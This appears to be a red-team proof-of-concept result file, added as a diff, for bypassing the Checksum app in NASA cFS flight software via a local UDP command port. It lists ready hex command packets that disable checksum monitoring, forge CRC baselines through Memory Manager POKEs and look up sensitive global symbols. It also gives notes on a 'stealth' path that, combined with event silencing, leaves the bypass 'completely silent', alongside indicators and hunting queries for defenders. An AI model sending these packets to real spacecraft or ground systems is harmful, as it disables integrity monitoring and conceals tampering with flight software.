@@ -1,0 +1,183 @@
+{
+  "poc_id": "POC-29",
+  "poc_name": "CS Checksum Bypass (CS-18)",
+  "finding_id": "CS-18",
+  "timestamp": "20260504_102625",
+  "cfs_host": "127.0.0.1",
+  "ci_port": 1234,
+  "cs_mid": "0x189C",
+  "mm_mid": "0x1888",
+  "dry_run": false,
+  "mitre_attack": [
+    "T1562.001 (Disable or Modify Tools)",
+    "T1565.001 (Stored Data Manipulation)",
+    "T1036.005 (Masquerading)",
+    "T1070.006 (Indicator Removal: Timestomp)"
+  ],
+  "sparta": [
+    "DE-0005 (Disable/Impair Integrity Monitoring)",
+    "EX-0001.01 (Code Execution via Spoofed Command)",
+    "FP-0001 (Footprint Reduction)"
+  ],
+  "success": true,
+  "phase_a": {
+    "cs_active": false,
+    "active_mid": null,
+    "mids_probed": [
+      "0x189C"
+    ],
+    "noop_hex": "189cc000000100ba",
+    "note": "CS app not detected — Draco rc5 default bundle does NOT include CS. Packets transmitted and documented for environments where CS is deployed.",
+    "evs_new_lines": []
+  },
+  "phase_b": {
+    "report_pkts": [
+      {
+        "cmd": "REPORT_BASELINE_CFECORE",
+        "hex": "189cc001000104bf",
+        "len": 8
+      },
+      {
+        "cmd": "REPORT_BASELINE_OS",
+        "hex": "189cc002000108b0",
+        "len": 8
+      }
+    ],
+    "evs_baseline_lines": []
+  },
+  "phase_c": {
+    "pkt_hex": "189cc003000102bb",
+    "sent": true,
+    "evs_lines": [],
+    "cs_disabled_confirmed": false
+  },
+  "phase_d": {
+    "poke_targets": [
+      {
+        "sym_name": "MM_AppData",
+        "offset": 0,
+        "value": "0x00000000",
+        "desc": "CmdCounter = 0 — safe demonstration POKE",
+        "hex": "1888c008005103fa200100000000000000000000000000004d4d5f41707044617461000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000"
+      }
+    ],
+    "lookup_pkts": [
+      {
+        "sym": "MM_AppData",
+        "desc": "MM_AppData.CmdCounter offset 0 — safe demo target",
+        "hex": "1888c004004909c500000000000000004d4d5f41707044617461000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000"
+      },
+      {
+        "sym": "CFE_ES_Global",
+        "desc": "cFE ES global state — high-value recon symbol",
+        "hex": "1888c0050049099700000000000000004346455f45535f476c6f62616c000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000"
+      },
+      {
+        "sym": "CFE_EVS_Global",
+        "desc": "cFE EVS global — silent mode interaction",
+        "hex": "1888c006004909c200000000000000004346455f4556535f476c6f62616c0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000"
+      },
+      {
+        "sym": "CS_AppData",
+        "desc": "CS app state — direct baseline table access",
+        "hex": "1888c007004909d6000000000000000043535f41707044617461000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000"
+      }
+    ],
+    "evs_lines": [],
+    "cs_table_poke_pkt": {
+      "sym": "CS_AppData",
+      "value": "0xDEADBEEF",
+      "desc": "Forge CS baseline CRC (Phase G advanced — NOT sent by default)",
+      "hex": "1888c009005103c920010000efbeadde000000000000000043535f41707044617461000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+      "sent": false
+    }
+  },
+  "phase_e": {
+    "recompute_pkts": [
+      {
+        "cmd": "RECOMPUTE_CFECORE",
+        "hex": "189cc00a000105b5",
+        "len": 8
+      },
+      {
+        "cmd": "RECOMPUTE_OS",
+        "hex": "189cc00b000109b8",
+        "len": 8
+      }
+    ],
+    "evs_lines": [],
+    "recompute_confirmed": false
+  },
+  "phase_f": {
+    "enable_hex": "189cc00c000103b5",
+    "evs_lines": [],
+    "mismatch_detected": false
+  },
+  "phase_g": {
+    "method": "direct_cs_table_poke",
+    "targets": [
+      {
+        "sym": "CS_AppData",
+        "field_offset": 8,
+        "forge_value": "0x00000000",
+        "desc": "Forge cFE Core CRC baseline to 0x00000000 — CS always passes",
+        "hex": "1888c00d005103e72001000000000000080000000000000043535f41707044617461000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "sent": false
+      },
+      {
+        "sym": "CS_AppData",
+        "field_offset": 28,
+        "forge_value": "0x00000000",
+        "desc": "Forge OS code CRC baseline",
+        "hex": "1888c00e005103f020010000000000001c0000000000000043535f41707044617461000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "sent": false
+      }
+    ],
+    "sent": false,
+    "note": "Packets documented (not sent). Use --poke-cs-table to activate stealth mode. Requires MM app present + CS_AppData symbol resolvable.",
+    "crc_demo": {
+      "input": "0x00 * 64 bytes",
+      "crc32": "0x758D6336",
+      "note": "zlib.crc32(b'\\x00' * 64) — example only"
+    }
+  },
+  "iocs": {
+    "network": [
+      "CCSDS APID 0x09C — CS CMD (disable/enable/recompute)",
+      "CCSDS APID 0x088 — MM CMD (POKE)",
+      "UDP dst 127.0.0.1:1234"
+    ],
+    "host": [
+      "EVS EID CS_DISABLE_ALL_INF — CS monitoring disabled",
+      "EVS EID CS_ENABLE_ALL_INF  — CS monitoring re-enabled",
+      "EVS EID CS_RECOMPUTE_CFECORE_DBG — baseline recompute started",
+      "EVS EID MM_POKE_INF — memory write"
+    ],
+    "evs_eids": {
+      "CS_DISABLE_ALL": "CS monitoring globally disabled",
+      "CS_ENABLE_ALL": "CS monitoring re-enabled (after baseline forge)",
+      "CS_RECOMPUTE_CFECORE": "cFE Core CRC recomputed to new value",
+      "CS_RECOMPUTE_OS": "OS code CRC recomputed",
+      "CS_RECOMPUTE_APP": "App CRC recomputed",
+      "CS_RECOMPUTE_MEMORY": "Memory region CRC recomputed",
+      "MM_POKE_INF": "MM arbitrary write (while CS disabled)"
+    },
+    "stealth_bypass_note": "Phase G uses MM POKE on CS_AppData.ResTable — NO disable/enable events. Only MM_POKE_INF generated. EVS Silent Mode (POC-25) can suppress that too.",
+    "hunting_queries": [
+      [
+        "EVS log scan",
+        "docker exec openc3-operator strings /ram/cfe_evs.log | grep -iE 'disable.*cs|cs.*disable|recompute.*baseline|cs.*mismatch'"
+      ],
+      [
+        "CCSDS CS CMD pcap",
+        "tshark -r capture.pcap -Y 'udp.dstport==1234 && data[0:2]==189C' -T fields -e frame.time -e ip.src -e data"
+      ],
+      [
+        "Sequence: DISABLE → POKE → ENABLE",
+        "Look for CS disable event followed within 10 lines by MM POKE then CS enable"
+      ]
+    ],
+    "poc25_evs_silence_bypass": "POC-25 DISABLE_APP_EVENT_TYPE CS → all CS EIDs suppressed. Phase G MM POKE generates only MM_POKE_INF (also suppressed by POC-25). After both POC-25 + POC-29, bypass is completely silent."
+  },
+  "success_reason": "CS not detected in Draco rc5 default bundle; bypass packets transmitted and documented. Effective in CS-enabled deployments."
+}
